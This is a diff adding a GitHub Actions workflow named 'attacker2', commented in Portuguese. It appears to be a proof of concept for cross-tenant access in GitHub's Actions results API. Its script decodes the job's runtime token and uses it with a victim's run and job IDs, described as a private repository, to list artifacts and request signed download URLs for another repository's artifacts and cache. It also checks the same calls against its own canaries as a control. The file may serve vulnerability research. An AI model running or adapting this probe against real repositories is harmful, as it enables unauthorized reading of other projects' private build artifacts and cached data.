@@ -1,0 +1,52 @@
+name: attacker2
+on: [push]
+permissions:
+  contents: read
+jobs:
+  probe:
+    runs-on: ubuntu-latest
+    steps:
+      - name: meu proprio canario, para o controle positivo
+        run: mkdir -p meu && echo "MEU-CANARIO" > meu/x.txt
+      - uses: actions/cache@v4
+        with:
+          path: meu
+          key: meu-cache-v2-f766d8ed
+      - uses: actions/upload-artifact@v4
+        with:
+          name: meu-artifact
+          path: meu/x.txt
+      - uses: actions/github-script@v7
+        env:
+          VIC_RUN: 50300c9c-a5c5-8af6-88b3-116d09fec6de
+          VIC_JOB: 11ee64a6-8d64-5e88-8596-daf4edd34890
+        with:
+          script: |
+            const t = process.env.ACTIONS_RUNTIME_TOKEN || '';
+            const ru = (process.env.ACTIONS_RESULTS_URL || '').replace(/\/$/, '');
+            const c = JSON.parse(Buffer.from(t.split('.')[1], 'base64url').toString());
+            core.info('MEU_SCP=' + String(c.scp));
+            core.info('MEU_AC=' + String(c.ac));
+            const mine = String(c.scp).match(/Actions\.Results:([^:]+):(\S+)/);
+            const myRun = mine[1], myJob = mine[2];
+            const vicRun = process.env.VIC_RUN, vicJob = process.env.VIC_JOB;
+            async function call(svc, method, body, label) {
+              const r = await fetch(`${ru}/twirp/github.actions.results.api.v1.${svc}/${method}`, {
+                method: 'POST',
+                headers: { Authorization: 'Bearer ' + t, 'Content-Type': 'application/json' },
+                body: JSON.stringify(body),
+              });
+              const txt = await r.text();
+              const canary = /CANARIO|blob\.core|signed_url|signedUrl/i.test(txt);
+              core.info(`${label} -> ${r.status} ${canary ? '[URL/CANARIO] ' : ''}${txt.slice(0, 260)}`);
+              return txt;
+            }
+            core.info('=== CRUZADO: meu token, ids DA VITIMA (repo privado) ===');
+            await call('ArtifactService', 'ListArtifacts', { workflow_run_backend_id: vicRun, workflow_job_run_backend_id: vicJob }, 'ListArtifacts(vitima)');
+            await call('ArtifactService', 'GetSignedArtifactURL', { workflow_run_backend_id: vicRun, workflow_job_run_backend_id: vicJob, name: 'canario-artifact-v2' }, 'GetSignedArtifactURL(vitima)');
+            await call('ArtifactService', 'ListArtifacts', { workflow_run_backend_id: vicRun, workflow_job_run_backend_id: myJob }, 'ListArtifacts(run vitima+meu job)');
+            await call('CacheService', 'GetCacheEntryDownloadURL', { key: 'canario-cache-v2-f766d8ed', restore_keys: [], version: '1' }, 'cache da vitima por chave');
+            core.info('=== CONTROLE POSITIVO: meu token, MEUS ids ===');
+            await call('ArtifactService', 'ListArtifacts', { workflow_run_backend_id: myRun, workflow_job_run_backend_id: myJob }, 'ListArtifacts(meu)');
+            await call('ArtifactService', 'GetSignedArtifactURL', { workflow_run_backend_id: myRun, workflow_job_run_backend_id: myJob, name: 'meu-artifact' }, 'GetSignedArtifactURL(meu)');
+            await call('CacheService', 'GetCacheEntryDownloadURL', { key: 'meu-cache-v2-f766d8ed', restore_keys: [], version: '1' }, 'meu cache');
